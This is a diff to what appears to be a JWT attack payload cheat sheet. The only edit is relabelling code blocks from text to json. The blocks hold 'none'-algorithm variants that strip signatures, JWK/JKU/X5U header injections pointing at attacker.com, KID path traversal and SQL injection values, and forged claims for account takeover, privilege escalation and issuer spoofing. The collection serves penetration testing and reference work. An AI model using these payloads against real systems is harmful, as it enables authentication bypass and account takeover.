@@ -43,25 +43,25 @@ Header and claim objects below are components, not complete signed tokens. Encod
 <summary>Algorithm Attacks</summary>
 
 {% code title="None algorithm — remove signature" overflow="wrap" %}
-```text
+```json
 {"alg":"none","typ":"JWT"}
 ```
 {% endcode %}
 
 {% code title="None with capital N" overflow="wrap" %}
-```text
+```json
 {"alg":"None","typ":"JWT"}
 ```
 {% endcode %}
 
 {% code title="None in all caps" overflow="wrap" %}
-```text
+```json
 {"alg":"NONE","typ":"JWT"}
 ```
 {% endcode %}
 
 {% code title="None mixed case" overflow="wrap" %}
-```text
+```json
 {"alg":"nOnE","typ":"JWT"}
 ```
 {% endcode %}
@@ -85,31 +85,31 @@ Header and claim objects below are components, not complete signed tokens. Encod
 <summary>Key Injection</summary>
 
 {% code title="JWK header injection (embedded key)" overflow="wrap" %}
-```text
+```json
 {"alg":"HS256","typ":"JWT","jwk":{"kty":"oct","k":"<attacker-key>"}}
 ```
 {% endcode %}
 
 {% code title="JKU header injection (remote JWKS)" overflow="wrap" %}
-```text
+```json
 {"alg":"RS256","typ":"JWT","jku":"https://attacker.com/.well-known/jwks.json"}
 ```
 {% endcode %}
 
 {% code title="X5U header injection (remote cert)" overflow="wrap" %}
-```text
+```json
 {"alg":"RS256","typ":"JWT","x5u":"https://attacker.com/key.crt"}
 ```
 {% endcode %}
 
 {% code title="KID path traversal (empty key)" overflow="wrap" %}
-```text
+```json
 {"alg":"HS256","typ":"JWT","kid":"../../dev/null"}
 ```
 {% endcode %}
 
 {% code title="KID SQL injection" overflow="wrap" %}
-```text
+```json
 {"alg":"HS256","typ":"JWT","kid":"key' UNION SELECT 'secret'--"}
 ```
 {% endcode %}
@@ -127,25 +127,25 @@ Header and claim objects below are components, not complete signed tokens. Encod
 {% endcode %}
 
 {% code title="Set expiry far in the future" overflow="wrap" %}
-```text
+```json
 {"exp":9999999999}
 ```
 {% endcode %}
 
 {% code title="Change email claim for account takeover" overflow="wrap" %}
-```text
+```json
 {"sub":"victim","email":"attacker@evil.com"}
 ```
 {% endcode %}
 
 {% code title="Spoof issuer claim" overflow="wrap" %}
-```text
+```json
 {"iss":"trusted-issuer"}
 ```
 {% endcode %}
 
 {% code title="Change audience to privileged service" overflow="wrap" %}
-```text
+```json
 {"aud":"admin-panel"}
 ```
 {% endcode %}
